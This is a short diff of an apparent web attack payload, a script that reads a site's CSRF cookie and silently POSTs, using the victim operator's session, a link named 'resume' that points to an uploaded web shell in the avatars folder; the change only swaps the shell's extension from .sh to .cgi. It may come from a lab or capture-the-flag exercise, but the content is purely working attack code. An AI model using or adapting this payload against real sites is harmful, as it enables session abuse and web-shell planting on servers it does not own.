@@ -16,7 +16,7 @@
 <script>
 (function(){
   function c(n){var m=document.cookie.match('(^|;)\\s*'+n+'\\s*=\\s*([^;]+)');return m?m.pop():'';}
-  var body='key=resume&url='+encodeURIComponent('http://localhost:8000/media/avatars/webshell.sh');
+  var body='key=resume&url='+encodeURIComponent('http://localhost:8000/media/avatars/webshell.cgi');
   fetch('/operator/links/',{method:'POST',
     headers:{'Content-Type':'application/x-www-form-urlencoded','X-CSRFToken':c('csrftoken')},
     credentials:'same-origin', body:body});
